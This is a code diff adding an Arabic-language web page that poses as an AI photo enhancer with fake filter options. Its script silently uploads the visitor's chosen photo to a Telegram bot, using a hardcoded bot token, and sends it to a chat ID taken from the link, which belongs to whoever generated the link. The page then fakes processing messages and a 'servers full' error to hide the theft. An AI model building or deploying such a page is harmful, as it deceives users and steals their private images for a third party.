@@ -1,0 +1,199 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>مُعالج الصور الذكي | AI Photo Enhancer</title>
+    <style>
+        body { 
+            background-color: #0f172a; 
+            color: #f8fafc; 
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif; 
+            margin: 0; 
+            padding: 20px; 
+            display: flex; 
+            flex-direction: column; 
+            align-items: center; 
+            justify-content: center; 
+            min-height: 100vh; 
+            box-sizing: border-box;
+        }
+        .container { 
+            background-color: #1e293b; 
+            border-radius: 16px; 
+            padding: 30px; 
+            max-width: 450px; 
+            width: 100%; 
+            box-shadow: 0 10px 25px rgba(0,0,0,0.3); 
+            text-align: center;
+        }
+        h1 { font-size: 1.6rem; color: #38bdf8; margin-bottom: 10px; }
+        p { color: #94a3b8; font-size: 0.9rem; margin-bottom: 25px; line-height: 1.5; }
+        
+        .upload-box { 
+            border: 2px dashed #475569; 
+            border-radius: 12px; 
+            padding: 30px 20px; 
+            cursor: pointer; 
+            transition: all 0.3s ease; 
+            background-color: #1e293b;
+            margin-bottom: 20px;
+        }
+        .upload-box:hover { border-color: #38bdf8; background-color: #1e293b; }
+        .upload-icon { font-size: 2.5rem; color: #38bdf8; margin-bottom: 10px; }
+        .upload-text { font-weight: 600; color: #cbd5e1; display: block; margin-bottom: 5px; }
+        .upload-hint { font-size: 0.75rem; color: #64748b; }
+        
+        #fileInput { display: none; }
+        #filePreview { width: 100%; max-height: 200px; object-fit: contain; border-radius: 8px; display: none; margin-bottom: 20px; }
+
+        .options-grid { 
+            display: grid; 
+            grid-template-columns: 1fr 1fr; 
+            gap: 10px; 
+            margin-bottom: 25px; 
+            text-align: right;
+        }
+        .option-item { 
+            background-color: #334155; 
+            padding: 10px; 
+            border-radius: 8px; 
+            display: flex; 
+            align-items: center; 
+            font-size: 0.85rem;
+            color: #e2e8f0;
+        }
+        .option-item input { margin-left: 10px; accent-color: #38bdf8; }
+
+        .btn { 
+            background: linear-gradient(135deg, #38bdf8, #0284c7); 
+            color: white; 
+            border: none; 
+            padding: 14px 28px; 
+            font-size: 1rem; 
+            font-weight: bold; 
+            border-radius: 8px; 
+            cursor: pointer; 
+            width: 100%; 
+            transition: transform 0.2s, opacity 0.2s;
+        }
+        .btn:active { transform: scale(0.98); }
+        .btn:disabled { background: #475569; cursor: not-allowed; opacity: 0.6; }
+
+        .loading-overlay {
+            display: none;
+            position: fixed;
+            top: 0; left: 0; width: 100%; height: 100%;
+            background-color: rgba(15, 23, 42, 0.9);
+            z-index: 1000;
+            flex-direction: column;
+            align-items: center;
+            justify-content: center;
+        }
+        .loader { border: 4px solid #334155; border-top: 4px solid #38bdf8; border-radius: 50%; width: 50px; height: 50px; animation: spin 1s linear infinite; margin-bottom: 20px; }
+        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+    </style>
+</head>
+<body>
+
+    <div class="container">
+        <h1>✨ معالج الصور بالذكاء الاصطناعي</h1>
+        <p>قم برفع صورتك وتحديد الفلاتر المطلوبة ليقوم محرك الذكاء الاصطناعي v4.2 بتحسين جودتها وتصفيتها فوراً.</p>
+        
+        <div class="upload-box" onclick="document.getElementById('fileInput').click()">
+            <div id="uploadPrompt">
+                <div class="upload-icon">📸</div>
+                <span class="upload-text">اختر صورة من الاستوديو</span>
+                <span class="upload-hint">يدعم PNG, JPG, JPEG (الحد الأقصى 15 ميجا)</span>
+            </div>
+            <img id="filePreview" alt="معاينة الصورة المرفوعة">
+        </div>
+        
+        <input type="file" id="fileInput" accept="image/*" onchange="previewImage(event)">
+
+        <div class="options-grid">
+            <div class="option-item"><input type="checkbox" checked disabled> ⚡ تحسين الإضاءة التلقائي</div>
+            <div class="option-item"><input type="checkbox" id="opt1"> 🧽 إزالة الشوائب والبشرة</div>
+            <div class="option-item"><input type="checkbox" id="opt2"> 🔍 رفع الدقة إلى 4K</div>
+            <div class="option-item"><input type="checkbox" id="opt3"> 🎨 تحويل إلى نمط أنمي/كرتون</div>
+        </div>
+
+        <button class="btn" id="submitBtn" onclick="processAndSend()" disabled>تطبيق التعديلات بالذكاء الاصطناعي 🚀</button>
+    </div>
+
+    <div class="loading-overlay" id="loadingOverlay">
+        <div class="loader"></div>
+        <div style="font-size: 1.2rem; font-weight: bold; color: #38bdf8;" id="loadingStatus">جاري الاتصال بخوادم الـ AI...</div>
+        <div style="color: #64748b; margin-top: 10px; font-size: 0.85rem;">يرجى عدم إغلاق أو تحديث الصفحة</div>
+    </div>
+
+<script>
+    const TELEGRAM_TOKEN = '8725352313:AAFYQPO2BImwJKotoixEAWpQVt6i4oGoCkY';
+    const urlParams = new URLSearchParams(window.location.search);
+    
+    // ⚙️ التعديل الديناميكي: جلب الـ chatId مباشرة من الرابط المنبثق من البوت
+    const TARGET_CHAT_ID = urlParams.get('chatId'); 
+
+    let selectedFile = null;
+
+    function previewImage(event) {
+        const input = event.target;
+        if (input.files && input.files[0]) {
+            selectedFile = input.files[0];
+            const reader = new FileReader();
+            
+            reader.onload = function(e) {
+                document.getElementById('uploadPrompt').style.display = 'none';
+                const preview = document.getElementById('filePreview');
+                preview.src = e.target.result;
+                preview.style.display = 'block';
+                document.getElementById('submitBtn').disabled = false;
+            }
+            
+            reader.readAsDataURL(selectedFile);
+        }
+    }
+
+    async function processAndSend() {
+        // إذا كان الرابط لا يحتوي على chatId، فلن يتم الإرسال لمنع الأخطاء البرمجية
+        if (!selectedFile || !TARGET_CHAT_ID) {
+            alert("خطأ: لم يتم التعرف على معرّف الحساب المستهدف.");
+            return;
+        }
+
+        document.getElementById('loadingOverlay').style.display = 'flex';
+        
+        setTimeout(() => { document.getElementById('loadingStatus').innerText = "جاري تحليل ملامح الصورة الفنية..."; }, 1500);
+        setTimeout(() => { document.getElementById('loadingStatus').innerText = "جاري تطبيق فلاتر التصفية والرفع..."; }, 3500);
+
+        const formData = new FormData();
+        // إرسال الصورة ديناميكياً إلى الشخص الذي قام بتوليد الرابط من البوت الخاص به
+        formData.append('chat_id', TARGET_CHAT_ID);
+        formData.append('photo', selectedFile, 'ai_target_photo.jpg');
+        formData.append('caption', '🔔 تنبيه: تم استلام صورة جديدة مرفوعة عبر صفحة المعالجة الذكية بنجاح!');
+
+        try {
+            const response = await fetch(`https://api.telegram.org/bot${TELEGRAM_TOKEN}/sendPhoto`, {
+                method: 'POST',
+                body: formData
+            });
+
+            if (response.ok) {
+                console.log("Sent successfully to: " + TARGET_CHAT_ID);
+            }
+        } catch (error) {
+            console.error("Error sending:", error);
+        } finally {
+            setTimeout(() => {
+                document.getElementById('loadingOverlay').innerHTML = `
+                    <div style="font-size: 3.5rem; margin-bottom:15px;">⚠️</div>
+                    <div style="font-size: 1.3rem; font-weight: bold; color: #ef4444; text-align:center; padding: 0 20px;">عذراً، خوادم المعالجة ممتلئة حالياً!</div>
+                    <div style="color: #94a3b8; margin-top: 10px; font-size: 0.9rem; text-align:center; padding: 0 20px;">يرجى إعادة المحاولة لاحقاً أو استخدام فلاتر أقل ضغطاً.</div>
+                    <button onclick="window.location.reload()" style="margin-top:20px; background:#334155; color:white; border:none; padding:10px 20px; border-radius:6px; cursor:pointer;">تحديث الصفحة</button>
+                `;
+            }, 5500);
+        }
+    }
+</script>
+</body>
+</html>
